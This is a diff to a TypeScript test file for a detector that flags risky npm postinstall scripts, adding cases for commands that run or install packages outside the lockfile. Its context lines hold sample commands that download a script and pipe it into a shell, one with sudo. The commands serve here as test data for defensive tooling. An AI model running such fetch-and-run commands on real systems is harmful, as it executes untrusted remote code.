@@ -6,6 +6,16 @@ import { riskyScripts } from '../../src/registry/scripts.ts';
 const why = (command: string) => riskyScripts({ postinstall: command })[0]?.why;
 
 describe('riskyScripts', () => {
+  it('flags what runs or installs a package outside the lockfile', () => {
+    for (const c of ['npx -y some-tool', 'pnpm dlx some-tool', 'yarn dlx some-tool', 'bunx some-tool', 'npm exec -- some-tool', 'cd x && bun x some-tool']) {
+      assert.equal(why(c), 'runs a package that is not in the lockfile', c);
+    }
+    for (const c of ['npm install some-lib', 'npm i --no-save @a/b', 'yarn add x']) assert.equal(why(c), 'installs packages that are not in the lockfile', c);
+    for (const c of ['npx only-allow pnpm', 'npx --no-install husky', 'npx node-gyp rebuild', 'npm run build', 'npm install', 'npm install --production', 'node npx.js']) {
+      assert.equal(why(c), undefined, c);
+    }
+  });
+
   it('flags commands that fetch and run something, or decode a payload', () => {
     assert.equal(why('curl -sSL https://x.example/i.sh | sh'), 'pipes a download into a shell');
     assert.equal(why('wget -qO- http://1.2.3.4/x | sudo bash'), 'pipes a download into a shell');
